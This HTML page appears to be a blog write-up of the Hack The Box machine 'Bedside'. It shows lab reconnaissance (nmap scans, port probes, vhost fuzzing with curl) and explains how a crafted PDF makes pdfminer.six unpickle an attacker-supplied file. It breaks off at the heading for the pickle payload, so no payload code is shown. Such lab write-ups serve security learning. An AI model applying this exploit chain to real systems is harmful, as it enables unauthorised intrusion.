@@ -1,0 +1,923 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta name="keywords" content="Hexo Theme Redefine">
+    
+    <meta name="author" content="Foued SAIDI">
+    <!-- preconnect -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+
+    
+    <!--- Seo Part-->
+    
+    <link rel="canonical" href="http://fouedsaidi.com/2026/12/02/hackthebox-bedside/"/>
+    <meta name="robots" content="index,follow">
+    <meta name="googlebot" content="index,follow">
+    <meta name="revisit-after" content="1 days">
+    
+        <meta name="description" content="OverviewBedside is a medium-difficulty Linux machine from Hack The Box that chains three fresh 2025-era deserialization bugs into one clean container-to-host story. We start by vhost-fuzzing our way t">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Hackthebox: Bedside">
+<meta property="og:url" content="http://fouedsaidi.com/2026/12/02/Hackthebox-Bedside/index.html">
+<meta property="og:site_name" content="Foued Saidi&#39;s Blog">
+<meta property="og:description" content="OverviewBedside is a medium-difficulty Linux machine from Hack The Box that chains three fresh 2025-era deserialization bugs into one clean container-to-host story. We start by vhost-fuzzing our way t">
+<meta property="og:locale" content="en_US">
+<meta property="og:image" content="http://fouedsaidi.com/images/HackTheBox/Machines/Bedside/Bedside.png">
+<meta property="article:published_time" content="2026-12-02T08:00:00.000Z">
+<meta property="article:modified_time" content="2026-12-19T11:03:36.870Z">
+<meta property="article:author" content="John Doe">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="http://fouedsaidi.com/images/HackTheBox/Machines/Bedside/Bedside.png">
+    
+    
+    <!--- Icon Part-->
+    <link rel="icon" type="image/png" href="/images/logo.png" sizes="192x192">
+    <link rel="apple-touch-icon" sizes="180x180" href="/images/logo.png">
+    <meta name="theme-color" content="#5618ff">
+    <link rel="shortcut icon" href="/images/logo.png">
+    <!--- Page Info-->
+    
+    <title>
+        
+            Hackthebox: Bedside -
+        
+        Foued Saidi&#39;s Blog
+    </title>
+    
+<link rel="stylesheet" href="/css/style.css">
+
+
+    
+        
+<link rel="stylesheet" href="/assets/build/styles.css">
+
+    
+
+    
+<link rel="stylesheet" href="/fonts/fonts.css">
+
+    
+<link rel="stylesheet" href="/fonts/Satoshi/satoshi.css">
+
+    
+<link rel="stylesheet" href="/fonts/Chillax/chillax.css">
+
+    <!--- Font Part-->
+    
+    
+    
+    
+
+    <!--- Inject Part-->
+    
+    <script id="hexo-configurations">
+    window.config = {"hostname":"fouedsaidi.com","root":"/","language":"en"};
+    window.theme = {"articles":{"style":{"font_size":"16px","line_height":1.5,"image_border_radius":"5px","image_alignment":"center","image_caption":true,"link_icon":true,"title_alignment":"left"},"word_count":{"enable":true,"count":true,"min2read":true},"author_label":{"enable":true,"auto":false,"list":[]},"code_block":{"copy":true,"style":"mac","font":{"enable":false,"family":null,"url":null}},"toc":{"enable":true,"max_depth":3,"number":false,"expand":true,"init_open":true},"copyright":{"enable":true,"default":"cc_by_nc_sa"},"lazyload":true,"recommendation":{"enable":false,"title":"Articles","limit":3,"mobile_limit":2,"placeholder":"/images/wallhaven-wqery6-light.webp","skip_dirs":[]}},"colors":{"primary":"#5618ff","secondary":null},"global":{"fonts":{"chinese":{"enable":false,"family":null,"url":null},"english":{"enable":false,"family":null,"url":null}},"content_max_width":"1000px","sidebar_width":"210px","hover":{"shadow":true,"scale":false},"scroll_progress":{"bar":true,"percentage":true},"website_counter":{"url":"https://busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js","enable":true,"site_pv":true,"site_uv":true,"post_pv":true},"single_page":true,"open_graph":true,"google_analytics":{"enable":false,"id":null}},"home_banner":{"enable":true,"style":"fixed","image":{"light":"/images/wallhaven-wqery6-light.webp","dark":"/images/wallhaven-wqery6-dark.webp"},"title":"Hello, I'm Foued SAIDI 👋","subtitle":{"text":[],"hitokoto":{"enable":false,"api":"https://v1.hitokoto.cn"},"typing_speed":50,"backing_speed":50,"starting_delay":500,"backing_delay":1200,"loop":true,"smart_backspace":true},"text_color":{"light":"#fff","dark":"#d1d1b6"},"text_style":{"title_size":"2.8rem","subtitle_size":"1.5rem","line_height":1.2},"custom_font":{"enable":false,"family":null,"url":null},"social_links":{"enable":true,"links":{"github":"https://github.com/kujen5","instagram":null,"zhihu":null,"twitter":"https://twitter.com/_kujen5","email":null,"linkedin":"https://www.linkedin.com/in/foued-saidi-pro/"},"qrs":{"weixin":null}}},"plugins":{"feed":{"enable":false},"aplayer":{"enable":false,"type":"fixed","audios":[{"name":null,"artist":null,"url":null,"cover":null}]},"mermaid":{"enable":false,"version":"9.3.0"}},"version":"2.5.2","navbar":{"auto_hide":false,"color":{"left":"#f78736","right":"#367df7","transparency":35},"links":{"Home":{"path":"/","icon":"fa-regular fa-house"},"Archives":{"path":"/archives","icon":"fa-regular fa-archive"},"Categories":{"path":"/categories","icon":"fa-regular fa-folder"},"About":{"icon":"fa-regular fa-user","submenus":{"Me":"/about","Github":"https://github.com/kujen5","LinkedIn":"https://www.linkedin.com/in/foued-saidi-pro/"}}},"search":{"enable":false,"preload":true}},"page_templates":{"friends_column":2,"tags_style":"blur"},"home":{"sidebar":{"enable":true,"position":"left","first_item":"menu","announcement":null,"links":{"Categories":{"path":"/categories","icon":"fa-regular fa-folder"}}},"article_date_format":"auto","categories":{"enable":true,"limit":2},"tags":{"enable":true,"limit":3}},"footerStart":"2023/12/22 00:00:00"};
+    window.lang_ago = {"second":"%s seconds ago","minute":"%s minutes ago","hour":"%s hours ago","day":"%s days ago","week":"%s weeks ago","month":"%s months ago","year":"%s years ago"};
+    window.data = {"masonry":false};
+  </script>
+    
+    <!--- Fontawesome Part-->
+    
+<link rel="stylesheet" href="/fontawesome/fontawesome.min.css">
+
+    
+<link rel="stylesheet" href="/fontawesome/brands.min.css">
+
+    
+<link rel="stylesheet" href="/fontawesome/solid.min.css">
+
+    
+<link rel="stylesheet" href="/fontawesome/regular.min.css">
+
+    
+    
+    
+    
+<meta name="generator" content="Hexo 7.0.0"></head>
+
+
+<body>
+<div class="progress-bar-container">
+    
+        <span class="scroll-progress-bar"></span>
+    
+
+    
+        <span class="pjax-progress-bar"></span>
+        <span class="swup-progress-icon">
+            <i class="fa-solid fa-circle-notch fa-spin"></i>
+        </span>
+    
+</div>
+
+
+<main class="page-container" id="swup">
+
+    
+
+    <div class="main-content-container">
+
+
+        <div class="main-content-header">
+            <header class="navbar-container">
+    
+    <div class="navbar-content">
+        <div class="left">
+            
+            <a class="logo-title" href="/">
+                
+                Foued Saidi&#39;s Blog
+                
+            </a>
+        </div>
+
+        <div class="right">
+            <!-- PC -->
+            <div class="desktop">
+                <ul class="navbar-list">
+                    
+                        
+                            <li class="navbar-item">
+                                <!-- Menu -->
+                                <a class="" 
+                                    href="/"  >
+                                    
+                                        
+                                            <i class="fa-regular fa-house"></i>
+                                        
+                                        HOME
+                                    
+                                </a>
+                                <!-- Submenu -->
+                                
+                            </li>
+                    
+                        
+                            <li class="navbar-item">
+                                <!-- Menu -->
+                                <a class="" 
+                                    href="/archives"  >
+                                    
+                                        
+                                            <i class="fa-regular fa-archive"></i>
+                                        
+                                        ARCHIVES
+                                    
+                                </a>
+                                <!-- Submenu -->
+                                
+                            </li>
+                    
+                        
+                            <li class="navbar-item">
+                                <!-- Menu -->
+                                <a class="" 
+                                    href="/categories"  >
+                                    
+                                        
+                                            <i class="fa-regular fa-folder"></i>
+                                        
+                                        CATEGORIES
+                                    
+                                </a>
+                                <!-- Submenu -->
+                                
+                            </li>
+                    
+                        
+                            <li class="navbar-item">
+                                <!-- Menu -->
+                                <a class="has-dropdown" 
+                                    href="#" onClick="return false;">
+                                    
+                                        
+                                            <i class="fa-regular fa-user"></i>
+                                        
+                                        ABOUT&nbsp;<i class="fa-solid fa-chevron-down"></i>
+                                    
+                                </a>
+                                <!-- Submenu -->
+                                
+                                    <ul class="sub-menu">
+                                    
+                                        <li>
+                                        <a href="/about">ME
+                                        </a>
+                                        </li>
+                                    
+                                        <li>
+                                        <a target="_blank" rel="noopener" href="https://github.com/kujen5">GITHUB
+                                        </a>
+                                        </li>
+                                    
+                                        <li>
+                                        <a target="_blank" rel="noopener" href="https://www.linkedin.com/in/foued-saidi-pro/">LINKEDIN
+                                        </a>
+                                        </li>
+                                    
+                                    </ul>
+                                
+                            </li>
+                    
+                    
+                </ul>
+            </div>
+            <!-- Mobile -->
+            <div class="mobile">
+                
+                <div class="icon-item navbar-bar">
+                    <div class="navbar-bar-middle"></div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Mobile drawer -->
+    <div class="navbar-drawer w-full absolute top-0 left-0 bg-background-color">
+        <ul class="drawer-navbar-list flex flex-col justify-start items-center">
+            
+                
+                    <li class="drawer-navbar-item text-base my-1.5 flex justify-center items-center">
+                        <a class="rounded-3xl py-1.5 px-5 hover:border hover:!text-primary active:!text-primary group " 
+                        href="/"  >
+                             
+                                
+                                    <i class="fa-regular fa-house"></i>
+                                
+                                HOME
+                            
+                        </a>
+                    </li>
+                    <!-- Submenu -->
+                    
+            
+                
+                    <li class="drawer-navbar-item text-base my-1.5 flex justify-center items-center">
+                        <a class="rounded-3xl py-1.5 px-5 hover:border hover:!text-primary active:!text-primary group " 
+                        href="/archives"  >
+                             
+                                
+                                    <i class="fa-regular fa-archive"></i>
+                                
+                                ARCHIVES
+                            
+                        </a>
+                    </li>
+                    <!-- Submenu -->
+                    
+            
+                
+                    <li class="drawer-navbar-item text-base my-1.5 flex justify-center items-center">
+                        <a class="rounded-3xl py-1.5 px-5 hover:border hover:!text-primary active:!text-primary group " 
+                        href="/categories"  >
+                             
+                                
+                                    <i class="fa-regular fa-folder"></i>
+                                
+                                CATEGORIES
+                            
+                        </a>
+                    </li>
+                    <!-- Submenu -->
+                    
+            
+                
+                    <li class="drawer-navbar-item text-base my-1.5 flex justify-center items-center">
+                        <a class="rounded-3xl py-1.5 px-5 hover:border hover:!text-primary active:!text-primary group has-dropdown" 
+                        href="#" onClick="return false;">
+                            
+                                
+                                    <i class="fa-regular fa-user"></i>
+                                
+                                ABOUT&nbsp;<i class="group-hover:rotate-180 transition-transform fa-solid fa-chevron-down"></i>
+                            
+                        </a>
+                    </li>
+                    <!-- Submenu -->
+                              
+                        
+                            <li class="drawer-navbar-item text-base flex justify-center items-center hover:underline active:underline hover:underline-offset-1 rounded-3xl">
+                                <a class="py-0.5" href="/about">ME</a>
+                            </li>
+                        
+                            <li class="drawer-navbar-item text-base flex justify-center items-center hover:underline active:underline hover:underline-offset-1 rounded-3xl">
+                                <a class="py-0.5" target="_blank" rel="noopener" href="https://github.com/kujen5">GITHUB</a>
+                            </li>
+                        
+                            <li class="drawer-navbar-item text-base flex justify-center items-center hover:underline active:underline hover:underline-offset-1 rounded-3xl">
+                                <a class="py-0.5" target="_blank" rel="noopener" href="https://www.linkedin.com/in/foued-saidi-pro/">LINKEDIN</a>
+                            </li>
+                        
+                    
+            
+
+        </ul>
+    </div>
+
+    <div class="window-mask"></div>
+
+</header>
+
+
+        </div>
+
+        <div class="main-content-body">
+
+            
+
+            <div class="main-content">
+
+                
+                    <div class="post-page-container">
+    <div class="article-content-container">
+
+        <div class="article-title relative w-full">
+            
+                <div class="w-full flex items-center pt-6 justify-start">
+                    <h1 class="article-title-regular text-second-text-color text-4xl md:text-6xl font-bold px-2 sm:px-6 md:px-8 py-3">Hackthebox: Bedside</h1>
+                </div>
+            
+            </div>
+
+        
+            <div class="article-header flex flex-row gap-2 items-center px-2 sm:px-6 md:px-8">
+                <div class="avatar w-[46px] h-[46px] flex-shrink-0 rounded-medium border border-border-color p-[1px]">
+                    <img src="/images/logo.png">
+                </div>
+                <div class="info flex flex-col justify-between">
+                    <div class="author flex items-center">
+                        <span class="name text-default-text-color text-lg font-semibold">Foued SAIDI</span>
+                        
+                            <span class="author-label ml-1.5 text-xs px-2 py-0.5 rounded-small text-third-text-color border border-shadow-color-1">Lv6</span>
+                        
+                    </div>
+                    <div class="meta-info">
+                        <div class="article-meta-info">
+    <span class="article-date article-meta-item">
+        <i class="fa-regular fa-pen-fancy"></i>&nbsp;
+        <span class="desktop">2026-12-02 11:00</span>
+        <span class="mobile">2026-12-02 11:00</span>
+        <span class="hover-info">Created</span>
+    </span>
+    
+        <span class="article-date article-meta-item">
+            <i class="fa-regular fa-wrench"></i>&nbsp;
+            <span class="desktop">2026-12-19 14:03:36</span>
+            <span class="mobile">2026-12-19 14:03:36</span>
+            <span class="hover-info">Updated</span>
+        </span>
+    
+
+    
+        <span class="article-categories article-meta-item">
+            <i class="fa-regular fa-folders"></i>&nbsp;
+            <ul>
+                
+                
+                    
+                        
+                        <li>
+                            <a href="/categories/Hackthebox/">Hackthebox</a>&nbsp;
+                        </li>
+                    
+                    
+                
+            </ul>
+        </span>
+    
+    
+
+    
+    
+    
+    
+        <span class="article-pv article-meta-item">
+            <i class="fa-regular fa-eye"></i>&nbsp;<span id="busuanzi_value_page_pv"></span>
+        </span>
+    
+</div>
+
+                    </div>
+                </div>
+            </div>
+        
+
+        
+
+
+        <div class="article-content markdown-body px-2 sm:px-6 md:px-8 pb-8">
+            <h2 id="Overview"><a href="#Overview" class="headerlink" title="Overview"></a>Overview</h2><p>Bedside is a medium-difficulty Linux machine from Hack The Box that chains three fresh 2025-era deserialization bugs into one clean container-to-host story. We start by vhost-fuzzing our way to a research portal that runs uploaded PDFs through <code>pdfminer.six</code>, abusing CVE-2025-64512 to smuggle a <code>pickle</code>-loaded CMap cache through a Type0 font’s <code>/Encoding</code> and land a shell as <code>datawrangler</code> inside a container. From there we reach an internal <code>esm.sh</code> image viewer on port 3000 and exploit its path-traversal LFI (CVE-2025-59341) to read the host filesystem, steal <code>developer</code>‘s SSH key and the user flag. Finally, a NOPASSWD MONAI training script that <code>torch.load</code>s the newest checkpoint (CVE-2025-58756, pickle under the hood) hands us root once we stage a malicious <code>.pt</code> through the shared volume we already own.</p>
+<p><figure class="image-caption"><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/images/HackTheBox/Machines/Bedside/Bedside.png"
+                      alt="Bedside-info-card"
+                ><figcaption>Bedside-info-card</figcaption></figure></p>
+<h2 id="Reconnaissance"><a href="#Reconnaissance" class="headerlink" title="Reconnaissance"></a>Reconnaissance</h2><p>We start with our usual full-port sweep:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -p- --min-rate 3000 -T4 -oN scan_allports.txt 10.129.52.177</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">Starting Nmap 7.98 ( https://nmap.org ) at 2026-07-21 14:41 +0000</span><br><span class="line">Note: Host seems down. If it is really up, but blocking our ping probes, try -Pn</span><br><span class="line">Nmap done: 1 IP address (0 hosts up) scanned in 1.06 seconds</span><br></pre></td></tr></table></figure></div>
+
+<p>“Host seems down.” Plenty of HTB boxes drop ICMP, so we re-run with <code>-Pn</code> to skip host discovery:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -Pn -p- --min-rate 3000 -T4 -oN scan_allports.txt 10.129.52.177</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">Nmap scan report for 10.129.52.177</span><br><span class="line">Host is up (0.38s latency).</span><br><span class="line">All 65535 scanned ports on 10.129.52.177 are in ignored states.</span><br><span class="line">Not shown: 65455 filtered tcp ports (no-response), 80 filtered tcp ports (host-unreach)</span><br></pre></td></tr></table></figure></div>
+
+<p>Every port <code>filtered</code>, with some explicitly <code>host-unreach</code>. That’s not a shy firewall, that’s “I have no route to this host.” Before blaming the box we sanity-check our own side:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">ip route get 10.129.52.177</span><br><span class="line"><span class="keyword">for</span> p <span class="keyword">in</span> 22 80 3000; <span class="keyword">do</span> <span class="built_in">timeout</span> 5 bash -c <span class="string">&quot;echo &gt; /dev/tcp/10.129.52.177/<span class="variable">$p</span>&quot;</span> 2&gt;/dev/null &amp;&amp; <span class="built_in">echo</span> <span class="string">&quot;<span class="variable">$p</span> OPEN&quot;</span> || <span class="built_in">echo</span> <span class="string">&quot;<span class="variable">$p</span> down&quot;</span>; <span class="keyword">done</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">10.129.52.177 via 10.10.16.1 dev tun0 src 10.10.16.32 uid 1002</span><br><span class="line">22 down</span><br><span class="line">80 down</span><br><span class="line">3000 down</span><br></pre></td></tr></table></figure></div>
+
+<p>The route is fine and tun0 is up, yet nothing answers. When the tunnel clearly works (it reached other machines earlier in the day) but one specific host stays dark, the usual culprit is that the box lives on a <strong>different VPN server</strong> than the one we’re connected to. Bedside is a <strong>Season 11</strong> machine, and Season 11 boxes sit on the <strong>EU Release Arena</strong> VPN, not the regular Labs VPN we happened to be on:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ps aux | grep <span class="string">&quot;[o]penvpn&quot;</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">openvpn --config /root/allin/machines_eu-3 (2).ovpn --daemon ...</span><br></pre></td></tr></table></figure></div>
+
+<p>That’s the Labs config. We swap the tunnel over to the Release Arena one and re-probe:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">sudo pkill -f <span class="string">&quot;machines_eu-3&quot;</span></span><br><span class="line">sudo openvpn --config /root/allin/release_arena_eu-release-2.ovpn</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">2026-07-21 16:59:00 net_addr_v4_add: 10.10.17.178/23 dev tun0</span><br><span class="line">2026-07-21 16:59:00 Initialization Sequence Completed</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">for</span> p <span class="keyword">in</span> 22 80 3000; <span class="keyword">do</span> <span class="built_in">timeout</span> 6 bash -c <span class="string">&quot;echo &gt; /dev/tcp/10.129.52.177/<span class="variable">$p</span>&quot;</span> 2&gt;/dev/null &amp;&amp; <span class="built_in">echo</span> <span class="string">&quot;<span class="variable">$p</span> OPEN&quot;</span> || <span class="built_in">echo</span> <span class="string">&quot;<span class="variable">$p</span> filtered&quot;</span>; <span class="keyword">done</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">22 OPEN</span><br><span class="line">80 OPEN</span><br><span class="line">3000 filtered</span><br></pre></td></tr></table></figure></div>
+
+<p>Same IP, different VPN server, and the box springs to life. Lesson banked: if a box is <code>filtered</code> but your VPN clearly works, check you’re on the right VPN server before burning an hour on nmap flags. Now the real scan:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -Pn -sC -sV -p22,80,3000 -oN scan_versions.txt 10.129.52.177</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">PORT     STATE    SERVICE VERSION</span><br><span class="line">22/tcp   open     ssh     OpenSSH 10.0p2 Debian 7+deb13u4 (protocol 2.0)</span><br><span class="line">80/tcp   open     http    Apache httpd 2.4.68</span><br><span class="line">|_http-title: Did not follow redirect to http://bedside.htb/</span><br><span class="line">|_http-server-header: Apache/2.4.68 (Debian)</span><br><span class="line">3000/tcp filtered ppp</span><br><span class="line">Service Info: Host: default; OS: Linux; CPE: cpe:/o:linux:linux_kernel</span><br></pre></td></tr></table></figure></div>
+
+<p>SSH, Apache on 80 redirecting us to the vhost <code>bedside.htb</code>, and port <strong>3000 still <code>filtered</code></strong>. That <code>filtered</code> (as opposed to <code>closed</code>) is meaningful: something is probably listening on 3000 but bound to localhost or behind the container network, so it’s not reachable from the outside. We’ll keep it in mind, that pattern usually means “internal service I’ll reach once I have a foothold.” Add the vhost:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">echo</span> <span class="string">&quot;10.129.52.177 bedside.htb&quot;</span> | sudo <span class="built_in">tee</span> -a /etc/hosts</span><br></pre></td></tr></table></figure></div>
+
+<h3 id="Vhost-Discovery"><a href="#Vhost-Discovery" class="headerlink" title="Vhost Discovery"></a>Vhost Discovery</h3><div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s http://bedside.htb/ | <span class="built_in">head</span> -40</span><br></pre></td></tr></table></figure></div>
+
+<p>The front page is a polished but static “Bedside Clinic” brochure, nothing to interact with, no forms, no login. When the primary vhost is a dead-end brochure, the next move on name-based Apache is to look for <strong>other virtual hosts</strong> on the same IP. No fuzzer handy, so we do it with plain <code>curl</code>: send different <code>Host:</code> headers and watch the response size. A vhost that actually exists returns a different-sized page than the default:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">for</span> v <span class="keyword">in</span> www research dev admin portal staging api mail <span class="built_in">test</span> intranet clinic; <span class="keyword">do</span></span><br><span class="line">  sz=$(curl -s -o /dev/null -w <span class="string">&quot;%&#123;size_download&#125;&quot;</span> -H <span class="string">&quot;Host: <span class="variable">$&#123;v&#125;</span>.bedside.htb&quot;</span> http://10.129.52.177/)</span><br><span class="line">  <span class="built_in">echo</span> <span class="string">&quot;  <span class="variable">$&#123;v&#125;</span>.bedside.htb -&gt; <span class="variable">$&#123;sz&#125;</span> bytes&quot;</span></span><br><span class="line"><span class="keyword">done</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">www.bedside.htb -&gt; 348 bytes</span><br><span class="line">research.bedside.htb -&gt; 3152 bytes      &lt;-- different!</span><br><span class="line">dev.bedside.htb -&gt; 348 bytes</span><br><span class="line">admin.bedside.htb -&gt; 350 bytes</span><br><span class="line">portal.bedside.htb -&gt; 351 bytes</span><br><span class="line">staging.bedside.htb -&gt; 352 bytes</span><br><span class="line">api.bedside.htb -&gt; 348 bytes</span><br><span class="line">mail.bedside.htb -&gt; 349 bytes</span><br><span class="line">test.bedside.htb -&gt; 349 bytes</span><br><span class="line">intranet.bedside.htb -&gt; 353 bytes</span><br><span class="line">clinic.bedside.htb -&gt; 351 bytes</span><br></pre></td></tr></table></figure></div>
+
+<p>Everything returns a ~348-byte “no such vhost” default <em>except</em> <code>research.bedside.htb</code> at 3152 bytes, a completely different real page. That size anomaly is the whole discovery method: we don’t need to read eleven pages, just spot which one refuses to be the default. Add it:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">echo</span> <span class="string">&quot;10.129.52.177 research.bedside.htb&quot;</span> | sudo <span class="built_in">tee</span> -a /etc/hosts</span><br></pre></td></tr></table></figure></div>
+
+<h2 id="Foothold-CVE-2025-64512-pdfminer-six-pickle-RCE"><a href="#Foothold-CVE-2025-64512-pdfminer-six-pickle-RCE" class="headerlink" title="Foothold - CVE-2025-64512 (pdfminer.six pickle RCE)"></a>Foothold - CVE-2025-64512 (pdfminer.six pickle RCE)</h2><p>First thing we do on the research portal is read its headers, not just the rendered page:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -sI http://research.bedside.htb/</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">HTTP/1.1 200 OK</span><br><span class="line">Server: Apache/2.4.68 (Debian)</span><br><span class="line">X-Powered-By: pdfminer.six</span><br><span class="line">Content-Type: text/html; charset=UTF-8</span><br></pre></td></tr></table></figure></div>
+
+<p>The <code>X-Powered-By: pdfminer.six</code> header is the single most important thing on the box, and we’d only catch it by looking at response headers. It names the exact library that processes uploads. The body tells us what it does with them:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s http://research.bedside.htb/ | grep -iE <span class="string">&quot;form|input|title|&lt;h1|&lt;h2|pdf|archive&quot;</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">&lt;title&gt;Bedside Research Portal - research.bedside.htb&lt;/title&gt;</span><br><span class="line">&lt;h1&gt;Bedside Research Portal&lt;/h1&gt;</span><br><span class="line">&lt;p&gt;... upload X-rays, fluoroscopy images, CT scans, and research documents to support AI model training ...&lt;/p&gt;</span><br><span class="line">&lt;p&gt;&lt;strong&gt;Important Notice:&lt;/strong&gt; ... accepted formats: jpeg, jpg, png, bmp, tiff, dcm, pdf.&lt;/p&gt;</span><br><span class="line">&lt;p&gt;&lt;em&gt;Collections can be uploaded as archives.&lt;/em&gt;&lt;/p&gt;</span><br><span class="line">&lt;h2&gt;Upload Research Files&lt;/h2&gt;</span><br><span class="line">&lt;form method=&quot;post&quot; enctype=&quot;multipart/form-data&quot;&gt;</span><br><span class="line">&lt;input type=&quot;file&quot; name=&quot;uploadFile&quot; required&gt;</span><br><span class="line">&lt;input type=&quot;submit&quot; value=&quot;Upload File&quot;&gt;</span><br></pre></td></tr></table></figure></div>
+
+<p>So we have a file-upload form (field <code>uploadFile</code>) that accepts <strong>PDF</strong>, mentions that <em>collections can be uploaded as archives</em> (so it takes gzip too), and is powered by <strong>pdfminer.six</strong>. That combination is the vulnerability.</p>
+<p>pdfminer.six shipped a genuinely nasty bug this year, <a class="link"   target="_blank" rel="noopener" href="https://github.com/advisories/GHSA-wf5f-4jwr-ppcp" >CVE-2025-64512 <i class="fa-regular fa-arrow-up-right-from-square fa-sm"></i></a>. When it parses a Type0 (composite) font, the font’s <code>/Encoding</code> entry can name a CMap. pdfminer resolves that name to a filename and <strong><code>pickle</code>-loads</strong> a gzipped <code>.pickle.gz</code> cache of the CMap. The name isn’t sanitised, so if we make <code>/Encoding</code> point at a <code>.pickle.gz</code> file <em>we</em> control, pdfminer unpickles it, and Python <code>pickle</code> deserialization of attacker data is arbitrary code execution via <code>__reduce__</code>.</p>
+<p>The portal gives us both halves we need: we can upload the malicious <code>.pickle.gz</code> (stored under the web uploads directory), and we can upload a PDF that references it by absolute path. So the attack is two files.</p>
+<p><strong>Payload 1 — the malicious pickle</strong>, a <code>__reduce__</code> that shells back to us:</p>
